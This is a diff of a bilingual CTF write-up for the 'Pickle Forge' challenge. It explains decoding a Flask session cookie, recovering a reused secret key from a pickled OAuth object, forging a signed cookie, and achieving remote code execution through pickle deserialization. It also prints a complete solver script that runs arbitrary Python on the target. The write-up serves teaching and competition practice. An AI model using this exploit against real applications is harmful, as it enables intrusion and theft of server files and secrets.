+    <span class="p">)</span>
+    <span class="n">payload</span> <span class="o">=</span> <span class="n">base64</span><span class="o">.</span><span class="n">b64encode</span><span class="p">(</span><span class="n">pickle</span><span class="o">.</span><span class="n">dumps</span><span class="p">(</span><span class="n">R</span><span class="p">(</span><span class="n">expr</span><span class="p">),</span> <span class="n">protocol</span><span class="o">=</span><span class="mi">4</span><span class="p">))</span><span class="o">.</span><span class="n">decode</span><span class="p">()</span>
+    <span class="n">state</span> <span class="o">=</span> <span class="s2">&quot;forge1234567890&quot;</span>
+    <span class="c1"># Flask&#39;s TaggedJSONSerializer décode {&quot; b&quot;: ...} en bytes au chargement.</span>
+    <span class="n">session</span> <span class="o">=</span> <span class="p">{</span>
+        <span class="s2">&quot;_permanent&quot;</span><span class="p">:</span> <span class="kc">True</span><span class="p">,</span>
+        <span class="s2">&quot;am_sso_csrf_token&quot;</span><span class="p">:</span> <span class="n">state</span><span class="p">,</span>
+        <span class="s2">&quot;am_sso_flow_&quot;</span> <span class="o">+</span> <span class="n">state</span><span class="p">:</span> <span class="p">{</span><span class="s2">&quot; b&quot;</span><span class="p">:</span> <span class="n">payload</span><span class="p">},</span>
+    <span class="p">}</span>
+    <span class="n">s</span> <span class="o">=</span> <span class="n">requests</span><span class="o">.</span><span class="n">Session</span><span class="p">()</span>
+    <span class="n">s</span><span class="o">.</span><span class="n">cookies</span><span class="o">.</span><span class="n">set</span><span class="p">(</span><span class="s2">&quot;session&quot;</span><span class="p">,</span> <span class="n">ser</span><span class="o">.</span><span class="n">dumps</span><span class="p">(</span><span class="n">session</span><span class="p">),</span>
+                  <span class="n">domain</span><span class="o">=</span><span class="s2">&quot;misc-pickleforge.challenges.bsides.shellmates.club&quot;</span><span class="p">,</span> <span class="n">path</span><span class="o">=</span><span class="s2">&quot;/&quot;</span><span class="p">)</span>
+    <span class="n">r</span> <span class="o">=</span> <span class="n">s</span><span class="o">.</span><span class="n">get</span><span class="p">(</span><span class="n">BASE</span> <span class="o">+</span> <span class="s2">&quot;/login/callback&quot;</span><span class="p">,</span> <span class="n">params</span><span class="o">=</span><span class="p">{</span><span class="s2">&quot;code&quot;</span><span class="p">:</span> <span class="s2">&quot;x&quot;</span><span class="p">,</span> <span class="s2">&quot;state&quot;</span><span class="p">:</span> <span class="n">state</span><span class="p">},</span> <span class="n">timeout</span><span class="o">=</span><span class="mi">20</span><span class="p">)</span>
+    <span class="n">m</span> <span class="o">=</span> <span class="n">re</span><span class="o">.</span><span class="n">search</span><span class="p">(</span><span class="sa">r</span><span class="s1">&#39;&lt;pre class=&quot;msg&quot;&gt;(.*?)&lt;/pre&gt;&#39;</span><span class="p">,</span> <span class="n">r</span><span class="o">.</span><span class="n">text</span><span class="p">,</span> <span class="n">re</span><span class="o">.</span><span class="n">S</span><span class="p">)</span>
+    <span class="n">out</span> <span class="o">=</span> <span class="n">html</span><span class="o">.</span><span class="n">unescape</span><span class="p">(</span><span class="n">m</span><span class="o">.</span><span class="n">group</span><span class="p">(</span><span class="mi">1</span><span class="p">))</span> <span class="k">if</span> <span class="n">m</span> <span class="k">else</span> <span class="n">r</span><span class="o">.</span><span class="n">text</span><span class="p">[:</span><span class="mi">500</span><span class="p">]</span>
+    <span class="c1"># Le serveur affiche : unexpected oauth flow object: &#39;&lt;résultat&gt;&#39;</span>
+    <span class="n">prefix</span> <span class="o">=</span> <span class="s2">&quot;unexpected oauth flow object: &quot;</span>
+    <span class="k">if</span> <span class="n">out</span><span class="o">.</span><span class="n">startswith</span><span class="p">(</span><span class="n">prefix</span><span class="p">):</span>
+        <span class="n">out</span> <span class="o">=</span> <span class="n">out</span><span class="p">[</span><span class="nb">len</span><span class="p">(</span><span class="n">prefix</span><span class="p">):]</span>
+        <span class="k">try</span><span class="p">:</span>
+            <span class="n">out</span> <span class="o">=</span> <span class="nb">eval</span><span class="p">(</span><span class="n">out</span><span class="p">)</span>  <span class="c1"># repr Python -&gt; valeur</span>
+        <span class="k">except</span> <span class="ne">Exception</span><span class="p">:</span>
+            <span class="k">pass</span>
+    <span class="k">return</span> <span class="n">out</span>
+
+<span class="k">if</span> <span class="vm">__name__</span> <span class="o">==</span> <span class="s2">&quot;__main__&quot;</span><span class="p">:</span>
+    <span class="n">expr</span> <span class="o">=</span> <span class="n">sys</span><span class="o">.</span><span class="n">argv</span><span class="p">[</span><span class="mi">1</span><span class="p">]</span> <span class="k">if</span> <span class="nb">len</span><span class="p">(</span><span class="n">sys</span><span class="o">.</span><span class="n">argv</span><span class="p">)</span> <span class="o">&gt;</span> <span class="mi">1</span> <span class="k">else</span> <span class="s2">&quot;open(&#39;/flag.txt&#39;).read()&quot;</span>
+    <span class="n">secret</span> <span class="o">=</span> <span class="n">extract_client_secret</span><span class="p">()</span>
+    <span class="n">result</span> <span class="o">=</span> <span class="n">exfil</span><span class="p">(</span><span class="n">secret</span><span class="p">,</span> <span class="n">expr</span><span class="p">)</span>
+    <span class="nb">print</span><span class="p">(</span><span class="sa">f</span><span class="s2">&quot;[+] résultat de eval(</span><span class="si">{</span><span class="n">expr</span><span class="si">!r}</span><span class="s2">) :&quot;</span><span class="p">)</span>
+    <span class="nb">print</span><span class="p">(</span><span class="n">result</span><span class="p">)</span></code></pre></div>
+<h2 id="le-flag">Le flag</h2>
 <div class="code-block" data-lang="text"><div class="code-head"><span class="code-lang">text</span><button class="code-copy" type="button" aria-label="Copy code">copy</button></div><pre class="highlight"><code>shellmates{p1ckl3_f0rg3d_s3ss10n_rc3}</code></pre></div>
-<h2 id="pourquoi-ca-marche-lecons">Pourquoi ça marche / leçons</h2>
+      </div>
+      <div class="article-body" data-lang-body="en" hidden>
+<blockquote>
+<p>A quiet museum. A missing flag. Go find it.</p>
+<p>A little bit guessy.</p>
+<p><strong>Author:</strong> H4ds</p>
+</blockquote>
+<p>The service is a Flask website: the <strong>Ashcombe Museum</strong>, with public pages (visits, exhibitions, collection, news…) and a members&rsquo; area reachable at <code>/login</code>. The challenge name, &ldquo;Pickle Forge&rdquo;, and the line &ldquo;A little bit guessy&rdquo; already point in the right direction: we need to spot a pickled object somewhere, then figure out where the secret that lets us forge our own is hidden.</p>
+<h2 id="en-a-javascript-free-museum-and-a-doomed-login-flow">A JavaScript-free museum and a doomed login flow</h2>
+<p>The site is a plain showcase website with no JavaScript. The &ldquo;Members&rdquo; link points to <code>/login?return_url=%2F</code>. Following <code>/login</code> redirects us to:</p>
+<div class="code-block" data-lang="text"><div class="code-head"><span class="code-lang">text</span><button class="code-copy" type="button" aria-label="Copy code">copy</button></div><pre class="highlight"><code>/sso/authorize?state=&lt;random value&gt;</code></pre></div>
+<p>The authorization page contains a POST form with a hidden <code>state</code> field. Submitting it sends the server to:</p>
+<div class="code-block" data-lang="text"><div class="code-head"><span class="code-lang">text</span><button class="code-copy" type="button" aria-label="Copy code">copy</button></div><pre class="highlight"><code>/login/callback?code=&lt;code&gt;&amp;state=&lt;state&gt;</code></pre></div>
+<p>which then answers <strong>400 Bad request: unable to complete sign-in</strong>. The server source obtained later confirms that token exchange is deliberately not implemented: a normal login can never complete. So there is no point trying to &ldquo;fix&rdquo; the OAuth flow or brute-force a password; what matters is what the server stores in the session cookie during that flow.</p>
+<h2 id="en-the-flask-cookie-can-be-read-without-the-key">The Flask cookie can be read without the key</h2>
+<p>After <code>GET /login</code>, the server sets a <code>session</code> cookie. Flask signs that cookie with <code>itsdangerous</code>, but its content is <strong>not encrypted</strong>: it is JSON compressed with zlib and then base64url-encoded, followed by the timestamp and signature. We can therefore read the payload without knowing the key:</p>
+<div class="code-block" data-lang="python"><div class="code-head"><span class="code-lang">python</span><button class="code-copy" type="button" aria-label="Copy code">copy</button></div><pre class="highlight"><code><span class="kn">import</span><span class="w"> </span><span class="nn">base64</span><span class="o">,</span><span class="w"> </span><span class="nn">zlib</span><span class="o">,</span><span class="w"> </span><span class="nn">json</span>
+<span class="n">parts</span> <span class="o">=</span> <span class="n">cookie</span><span class="o">.</span><span class="n">split</span><span class="p">(</span><span class="s2">&quot;.&quot;</span><span class="p">)</span>
+<span class="n">payload</span> <span class="o">=</span> <span class="n">parts</span><span class="p">[</span><span class="mi">1</span><span class="p">]</span> <span class="k">if</span> <span class="n">parts</span><span class="p">[</span><span class="mi">0</span><span class="p">]</span> <span class="o">==</span> <span class="s2">&quot;&quot;</span> <span class="k">else</span> <span class="n">parts</span><span class="p">[</span><span class="mi">0</span><span class="p">]</span>
+<span class="n">payload</span> <span class="o">+=</span> <span class="s2">&quot;=&quot;</span> <span class="o">*</span> <span class="p">(</span><span class="o">-</span><span class="nb">len</span><span class="p">(</span><span class="n">payload</span><span class="p">)</span> <span class="o">%</span> <span class="mi">4</span><span class="p">)</span>
+<span class="n">data</span> <span class="o">=</span> <span class="n">json</span><span class="o">.</span><span class="n">loads</span><span class="p">(</span><span class="n">zlib</span><span class="o">.</span><span class="n">decompress</span><span class="p">(</span><span class="n">base64</span><span class="o">.</span><span class="n">urlsafe_b64decode</span><span class="p">(</span><span class="n">payload</span><span class="p">)))</span></code></pre></div>
+<p>We get (among other things):</p>
+<div class="code-block" data-lang="python"><div class="code-head"><span class="code-lang">python</span><button class="code-copy" type="button" aria-label="Copy code">copy</button></div><pre class="highlight"><code><span class="p">{</span>
+  <span class="s2">&quot;_permanent&quot;</span><span class="p">:</span> <span class="kc">True</span><span class="p">,</span>
+  <span class="s2">&quot;am_sso_csrf_token&quot;</span><span class="p">:</span> <span class="s2">&quot;&lt;state&gt;&quot;</span><span class="p">,</span>
+  <span class="s2">&quot;am_sso_flow_&lt;state&gt;&quot;</span><span class="p">:</span> <span class="p">{</span>
+    <span class="s2">&quot; b&quot;</span><span class="p">:</span> <span class="s2">&quot;gASVxQ0AAAAAAACMCF9fbWFpbl9flIwJT0F1dGhGbG93...&quot;</span>
+  <span class="p">}</span>
+<span class="p">}</span></code></pre></div>
+<p>The <code>" b"</code> key is how Flask&rsquo;s JSON serializer (<code>TaggedJSONSerializer</code>) encodes a <code>bytes</code> object: an object serialized with <code>pickle</code> and then base64-encoded.</p>
+<p>Decoding that base64 and deserializing it with a homemade unpickler (the expected class is <code>__main__.OAuthFlow</code>) reveals the <code>OAuthFlow</code> object created by the application:</p>
+<div class="code-block" data-lang="python"><div class="code-head"><span class="code-lang">python</span><button class="code-copy" type="button" aria-label="Copy code">copy</button></div><pre class="highlight"><code><span class="n">OAuthFlow</span><span class="p">(</span>
+  <span class="n">client_id</span><span class="o">=</span><span class="s1">&#39;pickle-forge.apps.ashcombe.test&#39;</span><span class="p">,</span>
+  <span class="n">client_secret</span><span class="o">=</span><span class="s1">&#39;ashcombe-sso-client-secret-7f3d9a2c&#39;</span><span class="p">,</span>
+  <span class="n">redirect_uri</span><span class="o">=</span><span class="s1">&#39;http://misc-pickleforge.challenges.bsides.shellmates.club/login/callback&#39;</span><span class="p">,</span>
+  <span class="n">state</span><span class="o">=</span><span class="s1">&#39;&lt;state&gt;&#39;</span><span class="p">,</span>
+  <span class="n">return_url</span><span class="o">=</span><span class="s1">&#39;/&#39;</span><span class="p">,</span>
+  <span class="n">metadata</span><span class="o">=</span><span class="s1">&#39;ashcombe-sso-flow-metadata|&#39;</span> <span class="o">*</span> <span class="mi">120</span><span class="p">,</span>   <span class="c1"># padding for compression</span>
+<span class="p">)</span></code></pre></div>
+<p>The interesting part is the <strong><code>client_secret</code></strong>: <code>ashcombe-sso-client-secret-7f3d9a2c</code>. The repeated <code>metadata</code> field acts as padding to keep cookie compression predictable, but it is not what we are after here.</p>
+<h2 id="en-the-little-guess-the-sso-secret-is-also-the-flask-key">The little &ldquo;guess&rdquo;: the SSO secret is also the Flask key</h2>
+<p>The title &ldquo;Pickle Forge&rdquo; and the phrase &ldquo;A little bit guessy&rdquo; suddenly make complete sense:</p>
 <ul>
-<li><strong>Ne jamais désérialiser un objet avec <code>pickle</code> provenant d&rsquo;une source non fiable.</strong> Ici le cookie est signé, donc on pourrait croire qu&rsquo;il est sûr, mais la clé de signature fuit dans l&rsquo;objet lui-même.</li>
-<li><strong>Ne pas réutiliser un secret d&rsquo;un autre protocole comme clé de session</strong> : <code>client_secret</code> SSO == <code>SECRET_KEY</code> Flask, c&rsquo;est ce qui permet de forger le cookie.</li>
-<li><strong>Les cookies Flask sont signés, pas chiffrés</strong> : tout leur contenu est lisible côté client (ici on y trouve directement le secret).</li>
-<li><strong>Les messages d&rsquo;erreur qui incluent <code>repr(objet)</code></strong> sont un excellent canal d&rsquo;exfiltration quand on a un RCE aveugle.</li>
-<li>Erreur de débutant à éviter : essayer de « réparer » le flux OAuth ou de brute-forcer un mot de passe. Le code du challenge indique explicitement que l&rsquo;échange de token n&rsquo;est pas branché : la connexion normale est censée échouer.</li>
+<li>the OAuth flow contains a <strong>pickled</strong> object in the session;</li>
+<li>the <code>client_secret</code> sits in clear text inside that pickle;</li>
+<li>the application reuses that same secret as Flask&rsquo;s <strong><code>app.secret_key</code></strong>.</li>
 </ul>
+<p>It is written plainly in the server code (<code>server_app.txt</code>, retrieved through the exploit):</p>
+<div class="code-block" data-lang="python"><div class="code-head"><span class="code-lang">python</span><button class="code-copy" type="button" aria-label="Copy code">copy</button></div><pre class="highlight"><code><span class="n">SSO_CLIENT_ID</span> <span class="o">=</span> <span class="s2">&quot;pickle-forge.apps.ashcombe.test&quot;</span>
+<span class="n">SSO_CLIENT_SECRET</span> <span class="o">=</span> <span class="s2">&quot;ashcombe-sso-client-secret-7f3d9a2c&quot;</span>
+
+<span class="n">app</span> <span class="o">=</span> <span class="n">Flask</span><span class="p">(</span><span class="vm">__name__</span><span class="p">)</span>
+<span class="n">app</span><span class="o">.</span><span class="n">secret_key</span> <span class="o">=</span> <span class="n">SSO_CLIENT_SECRET</span></code></pre></div>
+<p>And the callback performs unsafe deserialization:</p>
+<div class="code-block" data-lang="python"><div class="code-head"><span class="code-lang">python</span><button class="code-copy" type="button" aria-label="Copy code">copy</button></div><pre class="highlight"><code><span class="n">flow</span> <span class="o">=</span> <span class="n">pickle</span><span class="o">.</span><span class="n">loads</span><span class="p">(</span><span class="n">serialized_flow</span><span class="p">)</span>
+<span class="k">if</span> <span class="ow">not</span> <span class="nb">isinstance</span><span class="p">(</span><span class="n">flow</span><span class="p">,</span> <span class="n">OAuthFlow</span><span class="p">):</span>
+    <span class="n">abort</span><span class="p">(</span><span class="mi">400</span><span class="p">,</span> <span class="n">description</span><span class="o">=</span><span class="sa">f</span><span class="s2">&quot;unexpected oauth flow object: </span><span class="si">{</span><span class="n">flow</span><span class="si">!r}</span><span class="s2">&quot;</span><span class="p">)</span></code></pre></div>
+<p>Two things follow immediately. With the key <code>ashcombe-sso-client-secret-7f3d9a2c</code>, we can <strong>re-sign our own Flask session cookies</strong> and therefore inject an arbitrary <code>bytes</code> object into <code>am_sso_flow_&lt;state&gt;</code>. And since the callback feeds that content to <code>pickle.loads()</code>, we get arbitrary code execution. Better still, when the object has an unexpected type, the error message <strong>prints <code>repr(flow)</code></strong>, giving us an output channel for whatever our code returns.</p>
+<h2 id="en-forging-a-cookie-that-runs-code">Forging a cookie that runs code</h2>
+<p>The Flask cookie format used here is <code>URLSafeTimedSerializer(secret, salt="cookie-session", signer_kwargs={"key_derivation": "hmac", "digest_method": "sha1"})</code>. To inject a <code>bytes</code> value into the session, we build a dictionary <code>{" b": base64(pickle)}</code>: when loaded, Flask&rsquo;s <code>TaggedJSONSerializer</code> turns it back into <code>bytes</code>. One subtlety: the <code>"am_sso_flow_&lt;state&gt;"</code> key must match the <code>state</code> sent in the URL and the <code>am_sso_csrf_token</code> value, otherwise the callback rejects the request before ever reaching <code>pickle.loads</code>.</p>
+<p>The payload relies on <code>__reduce__</code>:</p>
+<div class="code-block" data-lang="python"><div class="code-head"><span class="code-lang">python</span><button class="code-copy" type="button" aria-label="Copy code">copy</button></div><pre class="highlight"><code><span class="k">class</span><span class="w"> </span><span class="nc">R</span><span class="p">:</span>
+    <span class="k">def</span><span class="w"> </span><span class="fm">__init__</span><span class="p">(</span><span class="bp">self</span><span class="p">,</span> <span class="n">code</span><span class="p">):</span>
+        <span class="bp">self</span><span class="o">.</span><span class="n">code</span> <span class="o">=</span> <span class="n">code</span>
+    <span class="k">def</span><span class="w"> </span><span class="nf">__reduce__</span><span class="p">(</span><span class="bp">self</span><span class="p">):</span>
+        <span class="k">return</span> <span class="p">(</span><span class="nb">eval</span><span class="p">,</span> <span class="p">(</span><span class="bp">self</span><span class="o">.</span><span class="n">code</span><span class="p">,))</span></code></pre></div>
+<p>When <code>pickle.loads</code> runs, Python therefore calls <code>eval(expr)</code>. I send the request:</p>
+<div class="code-block" data-lang="text"><div class="code-head"><span class="code-lang">text</span><button class="code-copy" type="button" aria-label="Copy code">copy</button></div><pre class="highlight"><code>/login/callback?code=x&amp;state=forge1234567890</code></pre></div>
+<p>with a signed cookie containing <code>R("open('/flag.txt').read()")</code>. The callback runs <code>eval</code>, gets the flag string, then <code>isinstance(flow, OAuthFlow)</code> is false and the server responds:</p>
+<div class="code-block" data-lang="text"><div class="code-head"><span class="code-lang">text</span><button class="code-copy" type="button" aria-label="Copy code">copy</button></div><pre class="highlight"><code>unexpected oauth flow object: &#39;shellmates{p1ckl3_f0rg3d_s3ss10n_rc3}\n&#39;</code></pre></div>
+<p>That&rsquo;s it: the flag is readable straight from the 400 error body. The full reproducible script lives in <a href="../../../challenges/misc/pickle-forge/solve.py"><code>solve.py</code></a>. It first decodes the cookie from the legitimate flow to extract the secret, then forges the malicious cookie, triggers the callback and cleans up the output (Python <code>repr</code>) to print the result.</p>
+<div class="code-block" data-lang="text"><div class="code-head"><span class="code-lang">text</span><button class="code-copy" type="button" aria-label="Copy code">copy</button></div><pre class="highlight"><code>$ python3 solve.py
+[+] state = ...
+[+] OAuthFlow.client_id     = pickle-forge.apps.ashcombe.test
+[+] OAuthFlow.client_secret = ashcombe-sso-client-secret-7f3d9a2c  (== SECRET_KEY Flask)
+[+] résultat de eval(&quot;open(&#39;/flag.txt&#39;).read()&quot;) :
+shellmates{p1ckl3_f0rg3d_s3ss10n_rc3}</code></pre></div>
+<h2 id="en-the-full-script">The full script</h2>
+<p>The solver takes a Python expression as an argument (defaulting to <code>open('/flag.txt').read()</code>), which also makes it possible to retrieve the server code with <code>python3 solve.py "open('/app/app.py').read()"</code>.</p>
+<div class="code-block" data-lang="python"><div class="code-head"><span class="code-lang">python</span><button class="code-copy" type="button" aria-label="Copy code">copy</button></div><pre class="highlight"><code><span class="ch">#!/usr/bin/env python3</span>
+<span class="sd">&quot;&quot;&quot;Pickle Forge — solveur complet.</span>
+
+<span class="sd">1. Ouvre la page /login : le serveur place dans le cookie de session Flask un</span>
+<span class="sd">   objet OAuthFlow sérialisé avec pickle, encodé en base64.</span>
+<span class="sd">2. On décode ce pickle SANS secret (simple base64 + zlib sur le cookie Flask)</span>
+<span class="sd">   pour récupérer le client_secret SSO.</span>
+<span class="sd">3. Ce client_secret est réutilisé comme SECRET_KEY Flask : on peut donc</span>
+<span class="sd">   re-signer notre propre cookie de session.</span>
+<span class="sd">4. On forge une session contenant un pickle malveillant ; /login/callback</span>
+<span class="sd">   appelle pickle.loads() et exécute notre code. Le message d&#39;erreur 400</span>
+<span class="sd">   reflète l&#39;objet restauré (f&quot;unexpected oauth flow object: {flow!r}&quot;) :</span>
+<span class="sd">   on s&#39;en sert comme canal de sortie pour lire /flag.txt.</span>
+
+<span class="sd">Usage :</span>
+<span class="sd">    python3 solve.py                    # lit /flag.txt</span>
+<span class="sd">    python3 solve.py &quot;open(&#39;/app/app.py&#39;).read()&quot;</span>
+<span class="sd">&quot;&quot;&quot;</span>
+<span class="kn">import</span><span class="w"> </span><span class="nn">base64</span>
+<span class="kn">import</span><span class="w"> </span><span class="nn">html</span>
+<span class="kn">import</span><span class="w"> </span><span class="nn">io</span>
+<span class="kn">import</span><span class="w"> </span><span class="nn">pickle</span>
+<span class="kn">import</span><span class="w"> </span><span class="nn">re</span>
+<span class="kn">import</span><span class="w"> </span><span class="nn">sys</span>
+<span class="kn">import</span><span class="w"> </span><span class="nn">zlib</span>
+
+<span class="kn">import</span><span class="w"> </span><span class="nn">requests</span>
+<span class="kn">from</span><span class="w"> </span><span class="nn">itsdangerous</span><span class="w"> </span><span class="kn">import</span> <span class="n">URLSafeTimedSerializer</span>
+
+<span class="n">BASE</span> <span class="o">=</span> <span class="s2">&quot;https://misc-pickleforge.challenges.bsides.shellmates.club&quot;</span>
+
+<span class="k">class</span><span class="w"> </span><span class="nc">OAuthFlow</span><span class="p">:</span>
+    <span class="k">pass</span>
+
+<span class="k">class</span><span class="w"> </span><span class="nc">Unpickler</span><span class="p">(</span><span class="n">pickle</span><span class="o">.</span><span class="n">Unpickler</span><span class="p">):</span>
+    <span class="k">def</span><span class="w"> </span><span class="nf">find_class</span><span class="p">(</span><span class="bp">self</span><span class="p">,</span> <span class="n">module</span><span class="p">,</span> <span class="n">name</span><span class="p">):</span>
+        <span class="k">if</span> <span class="n">module</span> <span class="o">==</span> <span class="s2">&quot;__main__&quot;</span> <span class="ow">and</span> <span class="n">name</span> <span class="o">==</span> <span class="s2">&quot;OAuthFlow&quot;</span><span class="p">:</span>
+            <span class="k">return</span> <span class="n">OAuthFlow</span>
+        <span class="k">return</span> <span class="nb">super</span><span class="p">()</span><span class="o">.</span><span class="n">find_class</span><span class="p">(</span><span class="n">module</span><span class="p">,</span> <span class="n">name</span><span class="p">)</span>
+
+<span class="k">def</span><span class="w"> </span><span class="nf">decode_flask_cookie</span><span class="p">(</span><span class="n">cookie</span><span class="p">:</span> <span class="nb">str</span><span class="p">)</span> <span class="o">-&gt;</span> <span class="nb">dict</span><span class="p">:</span>
+<span class="w">    </span><span class="sd">&quot;&quot;&quot;Décode le payload zlib+base64 d&#39;un cookie de session Flask (sans vérifier la signature).&quot;&quot;&quot;</span>
+    <span class="n">parts</span> <span class="o">=</span> <span class="n">cookie</span><span class="o">.</span><span class="n">split</span><span class="p">(</span><span class="s2">&quot;.&quot;</span><span class="p">)</span>
+    <span class="n">payload</span> <span class="o">=</span> <span class="n">parts</span><span class="p">[</span><span class="mi">1</span><span class="p">]</span> <span class="k">if</span> <span class="n">parts</span><span class="p">[</span><span class="mi">0</span><span class="p">]</span> <span class="o">==</span> <span class="s2">&quot;&quot;</span> <span class="k">else</span> <span class="n">parts</span><span class="p">[</span><span class="mi">0</span><span class="p">]</span>
+    <span class="n">payload</span> <span class="o">+=</span> <span class="s2">&quot;=&quot;</span> <span class="o">*</span> <span class="p">(</span><span class="o">-</span><span class="nb">len</span><span class="p">(</span><span class="n">payload</span><span class="p">)</span> <span class="o">%</span> <span class="mi">4</span><span class="p">)</span>
+    <span class="k">return</span> <span class="nb">__import__</span><span class="p">(</span><span class="s2">&quot;json&quot;</span><span class="p">)</span><span class="o">.</span><span class="n">loads</span><span class="p">(</span><span class="n">zlib</span><span class="o">.</span><span class="n">decompress</span><span class="p">(</span><span class="n">base64</span><span class="o">.</span><span class="n">urlsafe_b64decode</span><span class="p">(</span><span class="n">payload</span><span class="p">)))</span>
+
+<span class="k">def</span><span class="w"> </span><span class="nf">extract_client_secret</span><span class="p">()</span> <span class="o">-&gt;</span> <span class="nb">str</span><span class="p">:</span>
+    <span class="n">s</span> <span class="o">=</span> <span class="n">requests</span><span class="o">.</span><span class="n">Session</span><span class="p">()</span>
+    <span class="n">r</span> <span class="o">=</span> <span class="n">s</span><span class="o">.</span><span class="n">get</span><span class="p">(</span><span class="n">BASE</span> <span class="o">+</span> <span class="s2">&quot;/login&quot;</span><span class="p">,</span> <span class="n">allow_redirects</span><span class="o">=</span><span class="kc">True</span><span class="p">,</span> <span class="n">timeout</span><span class="o">=</span><span class="mi">20</span><span class="p">)</span>
+    <span class="n">state</span> <span class="o">=</span> <span class="n">re</span><span class="o">.</span><span class="n">search</span><span class="p">(</span><span class="sa">r</span><span class="s1">&#39;name=&quot;state&quot; value=&quot;([^&quot;]+)&quot;&#39;</span><span class="p">,</span> <span class="n">r</span><span class="o">.</span><span class="n">text</span><span class="p">)</span><span class="o">.</span><span class="n">group</span><span class="p">(</span><span class="mi">1</span><span class="p">)</span>
+    <span class="n">sess</span> <span class="o">=</span> <span class="n">decode_flask_cookie</span><span class="p">(</span><span class="n">s</span><span class="o">.</span><span class="n">cookies</span><span class="p">[</span><span class="s2">&quot;session&quot;</span><span class="p">])</span>
+    <span class="n">flow_key</span> <span class="o">=</span> <span class="nb">next</span><span class="p">(</span><span class="n">k</span> <span class="k">for</span> <span class="n">k</span> <span class="ow">in</span> <span class="n">sess</span> <span class="k">if</span> <span class="n">k</span><span class="o">.</span><span class="n">startswith</span><span class="p">(</span><span class="s2">&quot;am_sso_flow_&quot;</span><span class="p">))</span>
+    <span class="n">blob</span> <span class="o">=</span> <span class="n">sess</span><span class="p">[</span><span class="n">flow_key</span><span class="p">][</span><span class="s2">&quot; b&quot;</span><span class="p">]</span>
+    <span class="n">flow</span> <span class="o">=</span> <span class="n">Unpickler</span><span class="p">(</span><span class="n">io</span><span class="o">.</span><span class="n">BytesIO</span><span class="p">(</span><span class="n">base64</span><span class="o">.</span><span class="n">b64decode</span><span class="p">(</span><span class="n">blob</span><span class="p">)))</span><span class="o">.</span><span class="n">load</span><span class="p">()</span>
+    <span class="nb">print</span><span class="p">(</span><span class="sa">f</span><span class="s2">&quot;[+] state = </span><span class="si">{</span><span class="n">state</span><span class="si">}</span><span class="s2">&quot;</span><span class="p">)</span>
+    <span class="nb">print</span><span class="p">(</span><span class="sa">f</span><span class="s2">&quot;[+] OAuthFlow.client_id     = </span><span class="si">{</span><span class="n">flow</span><span class="o">.</span><span class="n">client_id</span><span class="si">}</span><span class="s2">&quot;</span><span class="p">)</span>
+    <span class="nb">print</span><span class="p">(</span><span class="sa">f</span><span class="s2">&quot;[+] OAuthFlow.client_secret = </span><span class="si">{</span><span class="n">flow</span><span class="o">.</span><span class="n">client_secret</span><span class="si">}</span><span class="s2">  (== SECRET_KEY Flask)&quot;</span><span class="p">)</span>
+    <span class="k">return</span> <span class="n">flow</span><span class="o">.</span><span class="n">client_secret</span>
+
+<span class="k">class</span><span class="w"> </span><span class="nc">R</span><span class="p">:</span>
+<span class="w">    </span><span class="sd">&quot;&quot;&quot;Objet dont le __reduce__ exécute eval(code) au moment du pickle.loads.&quot;&quot;&quot;</span>
+    <span class="k">def</span><span class="w"> </span><span class="fm">__init__</span><span class="p">(</span><span class="bp">self</span><span class="p">,</span> <span class="n">code</span><span class="p">):</span>
+        <span class="bp">self</span><span class="o">.</span><span class="n">code</span> <span class="o">=</span> <span class="n">code</span>
+
+    <span class="k">def</span><span class="w"> </span><span class="nf">__reduce__</span><span class="p">(</span><span class="bp">self</span><span class="p">):</span>
+        <span class="k">return</span> <span class="p">(</span><span class="nb">eval</span><span class="p">,</span> <span class="p">(</span><span class="bp">self</span><span class="o">.</span><span class="n">code</span><span class="p">,))</span>
+
+<span class="k">def</span><span class="w"> </span><span class="nf">exfil</span><span class="p">(</span><span class="n">secret</span><span class="p">:</span> <span class="nb">str</span><span class="p">,</span> <span class="n">expr</span><span class="p">:</span> <span class="nb">str</span><span class="p">)</span> <span class="o">-&gt;</span> <span class="nb">str</span><span class="p">:</span>
+    <span class="n">ser</span> <span class="o">=</span> <span class="n">URLSafeTimedSerializer</span><span class="p">(</span>
+        <span class="n">secret</span><span class="p">,</span> <span class="n">salt</span><span class="o">=</span><span class="s2">&quot;cookie-session&quot;</span><span class="p">,</span>
+        <span class="n">signer_kwargs</span><span class="o">=</span><span class="p">{</span><span class="s2">&quot;key_derivation&quot;</span><span class="p">:</span> <span class="s2">&quot;hmac&quot;</span><span class="p">,</span> <span class="s2">&quot;digest_method&quot;</span><span class="p">:</span> <span class="s2">&quot;sha1&quot;</span><span class="p">},</span>
+    <span class="p">)</span>
+    <span class="n">payload</span> <span class="o">=</span> <span class="n">base64</span><span class="o">.</span><span class="n">b64encode</span><span class="p">(</span><span class="n">pickle</span><span class="o">.</span><span class="n">dumps</span><span class="p">(</span><span class="n">R</span><span class="p">(</span><span class="n">expr</span><span class="p">),</span> <span class="n">protocol</span><span class="o">=</span><span class="mi">4</span><span class="p">))</span><span class="o">.</span><span class="n">decode</span><span class="p">()</span>
+    <span class="n">state</span> <span class="o">=</span> <span class="s2">&quot;forge1234567890&quot;</span>
+    <span class="c1"># Flask&#39;s TaggedJSONSerializer décode {&quot; b&quot;: ...} en bytes au chargement.</span>
+    <span class="n">session</span> <span class="o">=</span> <span class="p">{</span>
+        <span class="s2">&quot;_permanent&quot;</span><span class="p">:</span> <span class="kc">True</span><span class="p">,</span>
+        <span class="s2">&quot;am_sso_csrf_token&quot;</span><span class="p">:</span> <span class="n">state</span><span class="p">,</span>
+        <span class="s2">&quot;am_sso_flow_&quot;</span> <span class="o">+</span> <span class="n">state</span><span class="p">:</span> <span class="p">{</span><span class="s2">&quot; b&quot;</span><span class="p">:</span> <span class="n">payload</span><span class="p">},</span>
+    <span class="p">}</span>
+    <span class="n">s</span> <span class="o">=</span> <span class="n">requests</span><span class="o">.</span><span class="n">Session</span><span class="p">()</span>
+    <span class="n">s</span><span class="o">.</span><span class="n">cookies</span><span class="o">.</span><span class="n">set</span><span class="p">(</span><span class="s2">&quot;session&quot;</span><span class="p">,</span> <span class="n">ser</span><span class="o">.</span><span class="n">dumps</span><span class="p">(</span><span class="n">session</span><span class="p">),</span>
+                  <span class="n">domain</span><span class="o">=</span><span class="s2">&quot;misc-pickleforge.challenges.bsides.shellmates.club&quot;</span><span class="p">,</span> <span class="n">path</span><span class="o">=</span><span class="s2">&quot;/&quot;</span><span class="p">)</span>
